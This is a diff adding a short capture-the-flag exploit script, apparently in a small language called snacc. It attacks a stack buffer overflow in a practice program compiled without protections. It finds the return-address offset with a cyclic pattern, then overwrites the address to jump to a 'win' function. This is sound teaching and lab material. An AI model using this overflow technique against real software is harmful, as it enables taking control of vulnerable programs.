@@ -1,0 +1,26 @@
+use ctf
+
+// Overwrites a return address with that of `win`, in the program of overflow.c:
+// cc -O1 -no-pie -fno-stack-protector overflow.c -o overflow && snacc run . ./overflow
+
+main := (sys: System) -> Result {
+    args := sys.args()
+    args.len() != 1 => Err("usage: snacc run . PROGRAM")
+    program := sys.process.program(args[0])?
+    elf := ctf.Elf.parse(sys.fs.read(args[0])?)?
+    sys.stdout.print("{elf}")
+
+    // One run with a pattern says how far the return address is from the name.
+    mut first := ctf.start(&program)?
+    first.send!(ctf.cyclic(200), after = "name: ")?
+    _ = first.until!("crashed at ")?
+    Some(offset) := ctf.cyclic_find(ctf.address(first.line!()?)?) else =>
+        return Err("it crashed somewhere else")
+    sys.stdout.print("the return address is {offset} bytes behind the name")
+
+    mut second := ctf.start(&program)?
+    second.send!(ctf.flat([ctf.At(offset), elf.symbol("win")?]), after = "name: ")?
+    _ = second.line!()?
+    sys.stdout.print(second.line!()?)
+    Ok(())
+}
